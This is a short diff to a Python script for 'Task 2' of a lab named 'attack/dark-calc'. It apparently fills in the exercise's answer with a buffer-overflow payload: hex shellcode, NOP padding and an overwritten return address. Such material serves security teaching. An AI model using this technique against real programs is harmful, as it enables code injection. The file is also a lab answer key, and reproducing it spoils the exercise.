@@ -1,10 +1,9 @@
-#!/usr/bin/env python3
-"""Task 2: build the payload for attack/dark-calc.
-
-TODO: replace the empty payload with the bytes required by the lab.
-"""
+import struct
 import sys
 
-payload = b""
+shellcode = bytes.fromhex("bf0400000048b8871a400000000000ffd0")
+payload = shellcode + b"\x90"*(24-len(shellcode))
+payload += struct.pack("<Q",0x721000800fd0)
+payload += b"\n"
 
 sys.stdout.buffer.write(payload)
